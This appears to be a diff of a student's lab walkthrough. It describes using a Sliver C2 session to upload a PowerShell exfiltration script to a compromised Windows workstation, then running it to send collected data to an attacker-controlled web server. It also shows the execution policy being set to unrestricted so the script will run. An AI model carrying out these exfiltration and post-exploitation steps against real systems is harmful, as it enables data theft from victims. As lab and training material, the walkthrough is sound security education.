@@ -221,7 +221,7 @@ Back on kali, create a file ```/home/champuser/Public/upload.ps1```
 
 ![image](https://github.com/user-attachments/assets/f46f6bf9-22a0-4249-b711-7fab3643b04e)
 
-and add all of the following text:
+This is a script that will help us exfiltrate all the data we collected through the shell. add all of the following text:
 
 ```
 # upload file with form-data to a URL using powershell
@@ -274,3 +274,23 @@ move it to ```/var/www/html```
 Back in the **sliver-client** session, upload ```upload.ps1``` to **wks01** with ``` upload '/home/champuser/Public/upload.ps1' 'C:\Users\Public\Documents\up.ps1' ```
 
 ![image](https://github.com/user-attachments/assets/0fbfedda-104f-4110-81e7-3c07fdb0b0cb)
+
+start the shell back up, and run ```cd C:\Users\Public\Documents``` to get to the directory of ```info.txt```
+
+![image](https://github.com/user-attachments/assets/c554a1ae-2350-4657-992d-2f96640390e0)
+
+And do ```dir``` to confirm current directory contents
+
+![image](https://github.com/user-attachments/assets/f0abbf08-a8af-4a30-aa7e-c034ef91bedd)
+
+Lastly, do ```.\up.ps1``` to run the exfiltration script!
+
+NOTE: This did not immediately work. I needed to unrestrict my Windows Execution policy with ```Set-ExecutionPolicy Unrestricted``` to run the script, and I needed to replace my python HTTP server with a standard Apache server to get it to accept POST method requests.
+
+![image](https://github.com/user-attachments/assets/b947ff5c-c86b-434e-bba6-3f0bce917e05)
+
+![image](https://github.com/user-attachments/assets/a8f0d8d1-4719-4764-9eb3-66c76f05a0ce)
+
+![image](https://github.com/user-attachments/assets/a2d9006f-2a66-476a-987b-c8e38ea41b22)
+
+
